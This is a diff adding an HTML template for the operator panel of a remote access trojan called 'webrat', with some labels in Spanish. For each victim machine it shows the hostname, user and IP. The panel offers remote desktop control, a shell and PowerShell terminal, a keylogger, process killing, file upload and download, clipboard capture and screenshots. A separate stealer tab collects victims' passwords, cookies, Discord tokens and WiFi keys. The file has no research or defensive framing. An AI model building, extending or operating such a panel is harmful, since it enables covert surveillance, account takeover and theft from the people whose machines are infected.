@@ -1,0 +1,81 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>webrat - {{ s.hostname }}</title><link rel="stylesheet" href="/static/style.css"></head>
+<body data-sid="{{ s.id }}">
+<div class="shell">
+  <aside class="rail">
+    <div class="logo">&#9672;</div><a class="ico" href="/panel">&#8592;</a>
+    <div class="spacer"></div><a class="ico" href="/logout">&#9211;</a>
+  </aside>
+  <main class="content">
+    <header class="topbar">
+      <h1>{{ s.hostname or 'unknown' }} <small>{{ s.username }} &middot; {{ s.os_name }} &middot; {{ s.ip }}</small></h1>
+      <div class="tabs">
+        <button class="tab active" data-tab="rat">RAT</button>
+        <button class="tab" data-tab="stealer">STEALER</button>
+      </div>
+    </header>
+
+    <section id="tab-rat">
+      <div class="card">
+        <h2>Remote desktop
+          <span>
+            <button id="livebtn" class="mini">stream</button>
+            <button id="ctrlbtn" class="mini">control</button>
+          </span>
+        </h2>
+        <canvas id="screen" width="1280" height="720" tabindex="0"></canvas>
+        <p class="muted">stream = ver pantalla · control = enviar mouse/teclado</p>
+      </div>
+      <div class="split">
+        <div class="card">
+          <h2>Terminal</h2>
+          <div id="term" class="term"></div>
+          <form id="termform" class="row">
+            <select id="ttype"><option value="shell">shell</option><option value="powershell">powershell</option></select>
+            <input id="tcmd" placeholder="comando..." autocomplete="off"><button>run</button>
+          </form>
+        </div>
+        <div class="card">
+          <h2>Keylogger <span><button id="kltoggle" class="mini">start</button><button id="klclear" class="mini">clear</button></span></h2>
+          <pre id="keylog" class="out"></pre>
+        </div>
+      </div>
+      <div class="split">
+        <div class="card">
+          <h2>Processes <span><button class="mini" data-task="listproc">refresh</button></span></h2>
+          <form id="killform" class="row"><input id="killpid" placeholder="PID a matar"><button>kill</button></form>
+          <pre id="proc" class="out"></pre>
+        </div>
+        <div class="card">
+          <h2>Files <span><button class="mini" data-task="listdir" data-cmd=".">list .</button></span></h2>
+          <form id="fileform" class="row"><input id="fpath" placeholder="ruta..."><button>list</button></form>
+          <div class="row">
+            <input type="file" id="upfile"><button id="upbtn" type="button">upload</button>
+            <button id="dlbtn" type="button" class="mini">download path</button>
+          </div>
+          <pre id="files" class="out"></pre>
+        </div>
+      </div>
+      <div class="card">
+        <h2>Tools <span>
+          <button class="mini" data-task="clip_get">clipboard</button>
+          <button class="mini" data-task="wins_list">windows</button>
+          <button class="mini" data-task="screenshot">screenshot</button>
+        </span></h2>
+        <pre id="tools" class="out"></pre>
+      </div>
+    </section>
+
+    <section id="tab-stealer" class="hidden">
+      <div class="row"><button id="stealbtn" class="mini">run stealer</button><span id="stealstate" class="muted"></span></div>
+      <div class="card"><h2>Passwords</h2><div id="s-pass" class="tablebox"></div></div>
+      <div class="card"><h2>Cookies</h2><div id="s-cookie" class="tablebox"></div></div>
+      <div class="card"><h2>Tokens / Discord</h2><div id="s-token" class="tablebox"></div></div>
+      <div class="card"><h2>WiFi</h2><div id="s-wifi" class="tablebox"></div></div>
+      <div class="card"><h2>System</h2><div id="s-system" class="tablebox"></div></div>
+    </section>
+  </main>
+</div>
+<script src="/static/app.js"></script>
+</body></html>
